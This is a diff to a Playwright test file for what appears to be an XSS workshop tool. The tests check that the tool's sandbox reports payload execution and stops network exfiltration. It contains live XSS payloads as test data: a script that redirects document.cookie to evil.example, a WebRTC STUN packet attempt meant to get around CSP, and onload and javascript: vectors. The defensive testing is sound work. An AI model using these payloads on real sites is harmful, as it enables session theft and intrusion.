@@ -1,3 +1,4 @@
+import { createSocket } from 'node:dgram';
 import { expect, test, type Page } from '@playwright/test';
 
 // The XSS workshop through the real UI. The sandbox tester is the proof the unit tests cannot
@@ -123,10 +124,105 @@ test('a raw <img src> exfil is blocked by the frame CSP, never reaching the netw
   await out(page).getByRole('button', { name: 'Run in the sandbox', exact: true }).click();
   await expect(out(page).locator('.xss-report')).toBeVisible({ timeout: 10_000 });
   await expect(out(page).locator('.xss-attempts')).toContainText('evil.example/raw.png');
+  // Markup alone is not code: a blocked image is no proof that a script ran.
+  await expect(out(page)).toContainText('No script execution observed');
   // CSP blocks the load before the network: the abort route never saw it.
   await page.waitForTimeout(400);
   expect(w.routed).toEqual([]);
   expect(w.errors).toEqual([]);
+});
+
+async function sandbox(page: Page, payload: string) {
+  await page.locator('.input-text').fill(payload);
+  await mode(page, 'Sandbox');
+  await runBtn(page).click();
+  await out(page).getByRole('button', { name: 'Run in the sandbox', exact: true }).click();
+  await expect(out(page).locator('.xss-report')).toBeVisible({ timeout: 10_000 });
+}
+
+test('a redirect stealer is reported as run and as an attempt, and does not leave', async ({
+  page,
+  baseURL,
+}) => {
+  const w = await open(page, baseURL);
+  await sandbox(
+    page,
+    `<script>document.location='https://evil.example/c?'+document.cookie</script>`,
+  );
+  await expect(out(page)).toContainText('Payload executed');
+  await expect(out(page).locator('.xss-attempts')).toContainText('https://evil.example');
+  expect(w.routed).toEqual([]);
+});
+
+test('WebRTC, which no CSP covers, cannot send a packet from the sandbox', async ({
+  page,
+  baseURL,
+}) => {
+  const packets: number[] = [];
+  const stun = createSocket('udp4').on('message', (m) => packets.push(m.length));
+  await new Promise<void>((done) => stun.bind(0, '127.0.0.1', done));
+  const rtc = `const p=new RTCPeerConnection({iceServers:[{urls:'stun:127.0.0.1:${stun.address().port}'}]});p.createDataChannel('x');p.createOffer().then(o=>p.setLocalDescription(o))`;
+  await open(page, baseURL);
+  await sandbox(page, `<script>${rtc}</script>`);
+  await expect(out(page).locator('.xss-attempts')).toContainText('RTCPeerConnection');
+  await sandbox(page, `<iframe srcdoc="<script>${rtc}</script>"></iframe>`);
+  await page.waitForTimeout(1000);
+  expect(packets).toEqual([]);
+  stun.close();
+});
+
+test('payloads that need the page parser fire in the sandbox as they do in a real page', async ({
+  page,
+  baseURL,
+}) => {
+  await open(page, baseURL);
+  for (const p of [
+    '<svg onload=alert(1)>',
+    '<body onload=alert(1)>',
+    '<iframe src=javascript:alert(1)>',
+    '<script>var a = 1</script>',
+  ]) {
+    await sandbox(page, p);
+    await expect(out(page), p).toContainText('Payload executed');
+  }
+  for (const p of ['<b>inert</b>', '<script>alert(</script>', '<title>t</title>']) {
+    await sandbox(page, p);
+    await expect(out(page), p).toContainText('No script execution observed');
+  }
+});
+
+test('the sandbox button of the payload list runs the payload in its context', async ({
+  page,
+  baseURL,
+}) => {
+  await open(page, baseURL);
+  const contexts = [
+    'html',
+    'attr-double',
+    'attr-single',
+    'event-handler',
+    'url',
+    'js',
+    'js-string-single',
+    'js-string-double',
+    'js-string-template',
+    'comment',
+    'css',
+  ];
+  for (const context of contexts) {
+    await page.goto('./#/');
+    await page.goto('./#/tool/xss-workshop');
+    await page.locator('.input-text').fill('x');
+    await mode(page, 'Payloads');
+    await page.locator('#opt-xss-workshop-context').selectOption(context);
+    await runBtn(page).click();
+    await out(page)
+      .getByRole('button', { name: /sandbox/i })
+      .click();
+    await expect(page.locator('#opt-xss-workshop-mode')).toHaveValue('sandbox');
+    await out(page).getByRole('button', { name: 'Run in the sandbox', exact: true }).click();
+    await expect(out(page), context).toContainText('Payload executed', { timeout: 10_000 });
+  }
 });
 
 test('help mode gives the webhook.site walkthrough', async ({ page, baseURL }) => {
